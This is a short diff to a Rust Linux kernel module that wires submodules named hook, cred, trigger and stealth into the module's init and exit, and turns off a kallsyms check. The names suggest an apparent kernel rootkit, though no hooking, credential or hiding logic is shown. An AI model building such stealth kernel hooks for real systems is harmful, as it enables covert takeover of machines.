@@ -6,6 +6,7 @@ pub mod raw;
 #[path = "src/kallsyms.rs"]
 pub mod kallsyms;
 
+
 #[path = "src/hook.rs"]
 pub mod hook;
 
@@ -14,6 +15,7 @@ pub mod cred;
 
 #[path = "src/state.rs"]
 pub mod state;
+
 
 #[path = "src/trigger/mod.rs"]
 pub mod trigger;
@@ -39,14 +41,18 @@ impl kernel::Module for BKLmodule {
         pr_info!("init\n");
 
         kallsyms::init()?;
-        kallsyms::check()?;
+        hook::init()?;
+        trigger::install()?;
+        stealth::install()?;
+        // kallsyms::check()?;
         Ok(BKLmodule)
     }
 }
 
 impl Drop for BKLmodule {
     fn drop(&mut self) {
-        //trigger::remove();
+        trigger::remove();
+        stealth::remove();
         pr_info!("exit\n");
     }
 }
